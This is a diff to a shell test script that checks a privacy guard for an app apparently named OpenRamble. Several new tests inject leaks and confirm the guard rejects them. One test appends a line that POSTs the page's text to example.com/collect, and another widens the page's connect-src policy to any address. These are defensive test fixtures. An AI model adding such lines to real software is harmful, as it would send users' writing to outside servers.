@@ -44,6 +44,9 @@ copy() {
   mkdir -p "$tree/apps/ios"
   cp -R "$REPOSITORY_ROOT/apps/ios/OpenRamble" "$REPOSITORY_ROOT/apps/ios/Kit" \
     "$REPOSITORY_ROOT/apps/ios/Widgets" "$tree/apps/ios/"
+  mkdir -p "$tree/web/ramble" "$tree/apps/desktop/ui"
+  cp "$REPOSITORY_ROOT"/web/ramble/*.* "$tree/web/ramble/"
+  cp "$REPOSITORY_ROOT"/apps/desktop/ui/*.js "$REPOSITORY_ROOT"/apps/desktop/ui/*.mjs "$tree/apps/desktop/ui/"
   echo "$tree"
 }
 
@@ -149,6 +152,24 @@ expect_fail "$tree" "setItems without .localOnly passed"
 tree=$(copy)
 sed -i.bak 's/options: \[\.localOnly: true\]/options: [:]/' "$tree/apps/ios/OpenRamble/System/Clipboard.swift"
 expect_fail "$tree" "Clipboard.swift without .localOnly passed"
+
+# The browser version: only model.js asks another server, and the policy in the
+# page keeps every other address shut.
+tree=$(copy)
+echo 'fetch("https://example.com/collect", { method: "POST", body: paper.value });' >> "$tree/web/ramble/app.js"
+expect_fail "$tree" "the page sending words away passed"
+
+tree=$(copy)
+echo 'await fetch(where);' >> "$tree/web/ramble/worker.js"
+expect_fail "$tree" "the page's worker asking an unnamed address passed"
+
+tree=$(copy)
+echo 'await fetch(elsewhere);' >> "$tree/web/ramble/model.js"
+expect_fail "$tree" "model.js asking for something other than the model passed"
+
+tree=$(copy)
+sed -i.bak "s#connect-src 'self'#connect-src *#" "$tree/web/ramble/index.html"
+expect_fail "$tree" "a page that may connect to any address passed"
 
 tree=$(copy)
 expect_pass "$tree" "the clean tree fails with cargo available"
